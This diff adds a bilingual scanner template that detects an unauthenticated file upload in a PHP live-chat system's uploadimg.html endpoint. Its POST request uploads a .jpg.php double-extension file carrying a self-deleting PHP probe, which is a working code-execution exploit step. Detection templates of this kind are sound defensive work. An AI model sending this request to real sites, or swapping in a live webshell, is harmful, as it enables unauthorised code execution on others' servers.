@@ -1,0 +1,96 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-xopc-chatlive-uploadimg-html-writefile
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: /admin/event/uploadimg.html
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 访问上传页面探测 editormd 上传组件特征
+    ExecuteCondition: ''
+  - Method: POST
+    Url: /admin/event/uploadimg.html
+    Headers: "Content-Type: multipart/form-data; boundary=----WebKitFormBoundarytsconv1k"
+    PostData: "------WebKitFormBoundarytsconv1k\r\nContent-Disposition: form-data; name=\"editormd-image-file\"; filename=\"tsabce.jpg.php\"\r\nContent-Type: application/octet-stream\r\n\r\n<?php echo md5(42311);unlink(__FILE__);?>\r\n------WebKitFormBoundarytsconv1k--\r\n"
+    AdditionalParams: ''
+    Remark: 上传 jpg.php 双后缀探针文件，内容仅回显 md5 标记并自删除
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 0
+    Target: status
+    Condition: contains
+    Content: '500'
+    Logic: ''
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: body
+    Condition: contains
+    Content: editormd-image-file
+    Logic: and
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: 1
+    Target: status
+    Condition: contains
+    Content: '200'
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: .php
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: ''
+CvssScore: '9.8'
+Fingerprint: ''
+Lang: [php]
+Tags: [upload, rce]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: PHP Chat 在线客服系统 uploadimg.html 任意文件上传致代码执行
+    Description: |
+      该 PHP 在线客服系统 /admin/event/uploadimg.html 上传接口未鉴权且未校验扩展名，
+      editormd-image-file 表单字段可控上传文件名，.jpg.php 双后缀可被解析执行。
+      判定依据（**特征链**）：第 1 步 GET 该页面返回 500 且响应包含 editormd-image-file
+      组件特征；第 2 步上传只回显 md5(42311) 并自删除的 .jpg.php 探针文件，上传成功响应
+      中包含 .php 路径。两步同时命中才判定，组件特征 + 上传回显双重确认。
+      已知边界：上传文件执行一次即自删除，不在目标留持久文件；原利用链第 3 步需从
+      响应 JSON 提取动态落盘目录后取回验证，本模板未包含该步，极端情况下存在少量误报，
+      建议命中后人工复核。
+    Solution: |
+      对上传接口做鉴权与扩展名白名单校验，禁止双后缀绕过；上传目录禁用 PHP 解析。
+  en:
+    Name: PHP Chat Live uploadimg.html Arbitrary File Upload Leading to Code Execution
+    Description: |
+      The /admin/event/uploadimg.html upload endpoint of this PHP live-chat system has no
+      auth or extension validation; the editormd-image-file form field controls the saved
+      filename and a .jpg.php double extension gets parsed.
+      Detection (feature chain): step 1 GETs the page expecting 500 with the
+      editormd-image-file marker; step 2 uploads a .jpg.php probe that only echoes
+      md5(42311) and self-deletes; a successful upload response contains the .php path.
+      Both steps must hit, combining component fingerprint and upload echo.
+      Known limits: the probe self-deletes after one execution; the original chain's step 3
+      (fetch-back via the dynamic directory parsed from the JSON response) is not included,
+      so rare false positives are possible — verify manually on a hit.
+    Solution: |
+      Add auth and an extension whitelist to the upload endpoint, block double extensions;
+      disable PHP parsing in upload directories.
